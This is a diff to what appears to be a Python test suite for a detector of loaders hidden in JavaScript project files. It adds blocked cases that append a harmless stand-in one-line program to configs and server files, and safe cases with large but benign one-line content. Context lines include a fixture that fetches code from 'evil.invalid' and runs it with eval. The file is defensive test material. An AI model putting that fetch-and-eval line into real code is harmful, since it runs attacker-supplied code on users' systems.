@@ -27,7 +27,25 @@ NEXT_PKG = '{"name":"shop-demo","private":true,"scripts":{"dev":"next dev","buil
 EXPRESS_PKG = '{"name":"api","scripts":{"dev":"node server/index.js","start":"node server/index.js"},' \
               '"dependencies":{"express":"4.19.2","axios":"1.7.2","dotenv":"16.4.5"}}'
 
+# A long harmless one-line program (stands in for an injected payload), with and without an encoded blob.
+ONE_LINE = "".join(f"var a{i}=b{i}(c{i},{i});" for i in range(200))
+ONE_LINE_BLOB = "var z='" + "QUJD" * 600 + "';" + ONE_LINE
+APP_JS = "const express = require('express');\nconst app = express();\napp.get('/', (q, r) => r.send('ok'));\n" \
+         "app.use(express.json());\nmodule.exports = app;\n"
+
 MALICIOUS = [
+    # --- a whole program on one line, with no spaces hiding it --------------------------------------
+    ("M80 one-line program after a postcss config", "block", {
+        "package.json": NEXT_PKG,
+        "postcss.config.mjs": "const config = {\n  plugins: {\n    tailwindcss: {},\n  },\n};\nexport default config; " + ONE_LINE + "\n",
+    }),
+    ("M81 one-line program with a blob in a server file", "block", {
+        "package.json": EXPRESS_PKG, "server/index.js": APP_JS + ONE_LINE_BLOB + "\n",
+    }),
+    ("M82 config infected twice", "block", {
+        "package.json": NEXT_PKG,
+        "tailwind.config.js": "module.exports = {\n  content: [],\n  plugins: [],\n};\n" + ONE_LINE + "\n" + ONE_LINE + "\n",
+    }),
     # --- loaders hidden in files that run on `npm run dev` -------------------------------------------
     ("M01 tailwind config padded loader", "block", {
         "package.json": NEXT_PKG,
@@ -443,6 +461,19 @@ BENIGN = [
     ("B14 security tool with a malicious test fixture", "safe", {
         "src/detect.js": "module.exports = s => /eval\\(/.test(s);\n",
         "test/fixtures/evil.js": "fetch('https://evil.invalid').then(r=>r.text()).then(eval);\n",
+    }),
+    ("B80 tailwind config with a huge one-line colour table", "safe", {
+        "package.json": NEXT_PKG,
+        "tailwind.config.js": "module.exports = {\n  content: [],\n  theme: { colors: {" + ",".join(
+            f"c{i}:'#{i:06x}'" for i in range(500)) + "} },\n  plugins: [],\n};\n",
+    }),
+    ("B81 config with an inline SVG and CSS string", "safe", {
+        "package.json": NEXT_PKG,
+        "next.config.js": "const css = '" + "a{color:red;margin:0;}" * 300 + "';\nconst x = 1;\nconst y = 2;\nmodule.exports = { css };\n",
+    }),
+    ("B82 minified library used by the server", "safe", {
+        "package.json": EXPRESS_PKG, "server/index.js": APP_JS + "require('./lib.js');\n",
+        "server/lib.js": "/*! lib v1 */\n" + ONE_LINE + "\n",
     }),
     ("B15 webpack config with dynamic require", "safe", {
         "package.json": '{"name":"x","scripts":{"build":"webpack"}}',
